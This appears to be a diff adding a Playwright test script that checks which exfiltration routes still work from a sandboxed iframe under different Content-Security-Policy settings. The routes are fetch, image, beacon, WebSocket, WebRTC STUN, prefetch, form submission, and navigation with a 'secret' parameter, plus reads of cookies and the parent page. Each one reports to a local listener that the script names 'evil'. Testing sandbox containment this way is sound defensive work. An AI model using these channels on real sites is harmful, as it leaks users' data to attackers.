@@ -1,0 +1,23 @@
+// What can a program in a sandboxed frame still do? Each way out is tried against a local listener.
+const {chromium,firefox}=require('playwright'),http=require('http');
+const hits=[];const evil=http.createServer((q,r)=>{hits.push(q.url);r.setHeader('access-control-allow-origin','*');r.end('x')}).listen(9101);
+const APP=`<!doctype html><body><script>
+const E='http://127.0.0.1:9101/',R={};const T=async(n,f)=>{try{R[n]=String(await f()).slice(0,60)}catch(e){R[n]='no: '+e.name}};
+(async()=>{
+await T('fetch',()=>fetch(E+'fetch').then(()=>'sent'));
+await T('image',()=>new Promise((o,x)=>{const i=new Image;i.onload=()=>o('loaded');i.onerror=()=>o('error');i.src=E+'image'}));
+await T('beacon',()=>navigator.sendBeacon(E+'beacon','x'));
+await T('socket',()=>new Promise(o=>{const w=new WebSocket('ws://127.0.0.1:9101/socket');w.onerror=()=>o('error');w.onopen=()=>o('open')}));
+await T('cookie',()=>document.cookie+'read');await T('storage',()=>localStorage.length);await T('parent',()=>parent.document.title);
+await T('popup',()=>window.open(E+'popup')?'opened':'no');
+await T('rtc',async()=>{const p=new RTCPeerConnection({iceServers:[{urls:'stun:127.0.0.1:9102'}]});p.createDataChannel('x');await p.setLocalDescription(await p.createOffer());await new Promise(o=>setTimeout(o,600));return 'made'});
+await T('prefetch',()=>{const l=document.createElement('link');l.rel='prefetch';l.href=E+'prefetch';document.head.append(l);return 'added'});
+await T('form',()=>{const f=document.createElement('form');f.action=E+'form';document.body.append(f);f.submit();return 'tried'});
+parent.postMessage(R,'*');setTimeout(()=>{location.href=E+'navigate?secret'},500)})()
+<\/script>`;
+const CSP="default-src 'none'; script-src 'unsafe-inline'; style-src 'unsafe-inline'; img-src data: blob:; media-src data: blob:; webrtc 'block'; form-action 'none'";
+const CASES={'no sandbox':['',null,null],'sandbox=allow-scripts':['allow-scripts',null,null],'sandbox + rules in the app':['allow-scripts',CSP,null],'sandbox + rules in the app and in the page':['allow-scripts',CSP,"frame-src 'none'"]};
+const udp=require('dgram').createSocket('udp4');udp.on('message',()=>hits.push('rtc-packet'));udp.bind(9102);
+const srv=http.createServer((q,r)=>{const k=Object.keys(CASES)[+new URL(q.url,'http://x').searchParams.get('c')],[s,c,p]=CASES[k];r.setHeader('content-type','text/html');if(p)r.setHeader('content-security-policy',p);
+const d=(c?`<meta http-equiv="content-security-policy" content="${c}">`:'')+APP;r.end(`<!doctype html><title>secret title</title><script>addEventListener('message',e=>{window.R=e.data})</script><iframe ${k==='no sandbox'?'':`sandbox="${s}"`} srcdoc="${d.replace(/&/g,'&amp;').replace(/"/g,'&quot;')}"></iframe>`)}).listen(9100);
+(async()=>{for(const [bn,B] of [['chromium',chromium]]){const b=await B.launch();let i=0;for(const k of Object.keys(CASES)){hits.length=0;const c=await b.newContext(),p=await c.newPage();await p.goto('http://127.0.0.1:9100/?c='+i++);await p.waitForFunction('window.R',null,{timeout:9000}).catch(()=>{});await p.waitForTimeout(1200);console.log('\n##',bn,k,'\n',JSON.stringify(await p.evaluate('window.R')),'\n OUT:',[...new Set(hits)].join(' ')||'nothing');await c.close()}await b.close()}process.exit()})()
